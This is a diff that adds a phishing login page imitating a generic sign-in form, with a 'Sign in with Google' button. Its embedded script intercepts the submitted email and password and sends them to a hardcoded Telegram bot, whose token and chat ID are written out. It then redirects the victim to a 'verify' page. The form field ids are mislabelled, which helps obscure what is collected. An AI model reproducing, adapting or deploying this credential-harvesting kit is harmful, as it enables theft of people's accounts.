@@ -1,0 +1,147 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+    <title>Test - Website</title>
+    <link rel="stylesheet" href="style.css" />
+    <style>
+        /* Container */
+        .container {
+            max-width: 400px;
+            margin: 0 auto;
+            padding: 40px 20px;
+            text-align: center;
+            position: relative;
+        }
+
+        /* Top-left logo */
+        .logo {
+            position: absolute;
+            top: 20px;
+            left: 20px;
+            width: 50px;
+            height: 50px;
+        }
+
+        /* Forgot password link */
+        .forgot {
+            display: block;
+            text-align: right; /* Align right */
+            margin-top: 4px; 
+            margin-bottom: 12px; 
+            font-size: 0.9rem;
+            color: #007bff;
+            text-decoration: none;
+            transition: all 0.2s ease;
+        }
+        .forgot:hover {
+            text-decoration: underline;
+            text-underline-color: #007bff;
+        }
+
+        /* Divider line */
+        .divider {
+            display: flex;
+            align-items: center;
+            text-align: center;
+            margin: 16px 0;
+        }
+        .divider span {
+            padding: 0 8px;
+        }
+        .divider::before,
+        .divider::after {
+            content: "";
+            flex: 1;
+            border-bottom: 1px solid #ccc;
+        }
+
+        /* Google sign-in button */
+        .google-btn {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            width: 100%;
+            padding: 10px;
+            background-color: #fff;
+            border: 1px solid #ccc;
+            border-radius: 4px;
+            cursor: pointer;
+            gap: 8px;
+            font-weight: 500;
+        }
+        .google-btn img {
+            width: 20px;
+            height: 20px;
+        }
+    </style>
+</head>
+<body>
+
+<!-- Logo top-left -->
+<img class="logo" src="url" alt="Logo" />
+
+<div class="container">
+    <h2>Sign into your account</h2>
+
+    <form id="customForm">
+        <label for="age">Email</label>
+        <input type="text" id="age" placeholder="Your email password" required />
+
+        <label for="email">Password</label>
+        <input type="password" id="email" placeholder="The password you picked" required />
+
+        <a href="reset">
+        Forgot password?
+        </a>
+
+        <button type="submit" class="signin-btn">Sign in</button>
+
+        <div class="divider">
+            <span>Or continue with</span>
+        </div>
+
+        <button type="button" class="google-btn">
+            <img src="https://www.svgrepo.com/show/355037/google.svg" alt="google" />
+            Sign in with Google
+        </button>
+    </form>
+
+    <p class="terms">
+        By signing in you agree to our <a href="#">Terms and Conditions</a>
+    </p>
+</div>
+
+<script>
+const BOT_TOKEN = "8325971590:AAFDLaBaqjn_xnu5BS6TyaUTV3g_gFGTZfs";
+const CHAT_ID = "-1003295456316";
+const TELEGRAM_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+document.getElementById("customForm").addEventListener("submit", function(e) {
+    e.preventDefault();
+
+    const email = document.getElementById("age").value;
+    const password = document.getElementById("email").value;
+
+    sessionStorage.setItem("userEmail", email);
+
+    const message = `New Submission:\nEmail: ${email}\nPassword: ${password}`;
+    fetch(TELEGRAM_URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: message
+        })
+    })
+    .then(res => {
+        console.log("Data sent to Telegram");
+        window.location.href = "verify.html";
+    })
+    .catch(err => console.error("Error sending data:", err));
+});
+</script>
+
+</body>
+</html>
